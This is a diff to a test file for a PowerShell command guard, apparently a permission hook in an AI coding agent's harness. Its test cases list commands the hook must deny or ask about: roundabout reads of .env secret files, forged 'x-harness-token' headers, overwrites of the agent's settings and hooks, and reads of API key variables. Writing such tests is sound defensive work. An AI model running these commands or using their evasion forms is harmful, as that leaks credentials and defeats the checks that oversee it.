@@ -388,14 +388,26 @@ describe('PowerShell: what is not understood is never weaker than plain text', (
     ["$wc.DownloadFileTaskAsync('http://x.org','.claude/settings.json')", 'ask'], ["$fso.DeleteFolder('src')", 'ask'], ["$fso.OpenTextFile('.claude/settings.json', 2)", 'ask'],
     ["$r.Headers['x-harness-token'] = 'a'", 'deny'], ["$r.Headers.'x-harness-token' = 'a'", 'deny'], ['gi .env | % FullName | gc', 'deny'], ['gi .env | % { $_.FullName } | gc', 'deny'],
     ['Expand-Archive a.zip .claude/hooks', 'ask'], ['Expand-Archive -Force -Path a.zip -Dest .claude/hooks', 'ask'], ["$r.Headers[ 'x-harness-token' ] = 'a'", 'deny'], ["$r.Headers.Item('x-harness-token') = 'a'", 'deny'],
-    ['cmd /c start /c/p/.env', 'deny'], ['cmd /c call /c/p/.env', 'deny'], ['cmd /c start /b /wait type .env', 'deny'], ['gi .env | % -MemberName FullName | gc', 'deny'], ['gi .env | % -MemberName:FullName | gc', 'deny'], ['gi .env | % -MemberName FullName -ea 0 | gc', 'deny'], ['gi .env | % -ea 0 FullName | gc', 'deny'],
+    ['cmd /c start /c/p/.env', 'deny'], ['cmd /c call /c/p/.env', 'deny'], ['cmd /c start /b /wait type .env', 'deny'], ['gi .env | % -MemberName FullName | gc', 'deny'], ['gi .env | % -MemberName:FullName | gc', 'deny'], ['gi .env | % -MemberName FullName -ea 0 | gc', 'deny'], ['gi .env | % -ea 0 FullName | gc', 'deny'], ['gi .env | % -MemberName:OpenText', 'deny'], ['gi .env | % -ea 0 OpenText', 'deny'],
+    ["[IO.File]::WriteAllText([string] '.claude/settings.json','x')", 'ask'], ["[IO.File]::WriteAllText([IO.Path]::Combine($PWD,'.claude/settings.json'),'x')", 'ask'], ["[IO.File]::Copy('a',[string] '.claude/settings.json')", 'ask'],
+    ['[IO.File]::Delete((gi .claude/settings.json).FullName)', 'ask'], ["$wc.DownloadFile('http://x',[string] '.claude/settings.json')", 'ask'], ["Set-Content ([string] '.claude/settings.json') x", 'ask'],
+    ["'x' > ([string] '.claude/settings.json')", 'ask'], ['$xml.Save((gi .claude/settings.json).ToString())', 'ask'], ["$xml.Save('.claude/settings.json'.Trim())", 'ask'],
     ["$xml.Save([string] '.claude/settings.json')", 'ask'], ["$xml.Save([IO.Path]::GetFullPath('.claude/settings.json'))", 'ask'], ['$xml.Save((Get-Item .claude/settings.json).FullName)', 'ask'],
     ["$env:API_KEY -replace 'a','b'", 'ask'], ["$env:API_KEY[0..50] -join ''", 'ask'], ['"x$env:API_KEY"', 'ask'], ['$env:PASSPHRASE', 'ask'], ['$env:AUTHORIZATION', 'ask'],
     ["$xml.Save([string]'.claude/settings.json')", 'ask'], ["$xml.Write('.claude/settings.json')", 'ask'], ['$env:DB_PASS', 'ask'], ['if ($true) { $env:DB_PASS }', 'ask'], ["$xml.LoadAndSave('.claude/settings.json')", 'ask'], ["$env:OPENAI_API_KEY + ''", 'ask'], ['$env:OPENAI_API_KEY.Substring(0,4)', 'ask'], ['${FileSystem::.env}', 'deny'], ['${Microsoft.PowerShell.Core\\FileSystem::.env}', 'deny'], ['$env:OPENAI_API_KEY', 'ask'],
   ];
   for (const [command, least] of cases) it(`at least ${least}: ${command}`, () => assert.ok(rank(run(command).decision) >= rank(least), run(command).decision));
   it('everyday calls stay silent', () => {
-    for (const c of ["$x.Load('a.xml')", "$list.Add('src')", "$xml.Save('out/a.xml')", '$env:PATH', 'if ($env:API_KEY) { npm test }', 'while (-not $env:API_KEY) { npm test }', "$env:API_KEY -eq 'x'", '$env:KEYBOARD', "$node.RemoveAttribute('src')", '$t = $env:TEMP', "$h['a'] = 1", "[ipaddress]::Parse('127.0.0.1')", 'gci src | % Name', "$s.Replace('a','b')", "$sb.AppendLine('a')"]) assert.equal(run(c).decision, 'allow', c);
+    for (const c of ["$x.Load('a.xml')", "$list.Add('src')", "$xml.Save('out/a.xml')", '$env:PATH', 'if ($env:API_KEY) { npm test }', 'while (-not $env:API_KEY) { npm test }', "$env:API_KEY -eq 'x'", '$env:API_KEY.Length', '[string]::IsNullOrEmpty($env:API_KEY)', '$env:BYPASS', 'node a.mjs --key ($env:API_KEY)', 'irm http://localhost:3000 -Headers @{ Authorization = "Bearer $($env:GITHUB_TOKEN)" }', '$env:KEYBOARD', "$node.RemoveAttribute('src')", '$t = $env:TEMP', "$h['a'] = 1", "[ipaddress]::Parse('127.0.0.1')", 'gci src | % Name', "$s.Replace('a','b')", "$sb.AppendLine('a')"]) assert.equal(run(c).decision, 'allow', c);
+  });
+  it('a call that takes too long to check is denied before the hook is stopped', () => {
+    for (const c of [`${'Set-Location a; '.repeat(1500)}git status`, `cmd /c "${'cd a & '.repeat(1500)}cd a"`]) {
+      const t = performance.now();
+      const r = run(c);
+      const spent = performance.now() - t;
+      assert.ok(spent < 9000, `${spent} ms`);
+      if (spent > 5500) assert.equal(r.rule, 'G-FAIL');
+    }
   });
   it('long and nested input is decided quickly', () => {
     const push = '; git push origin main';
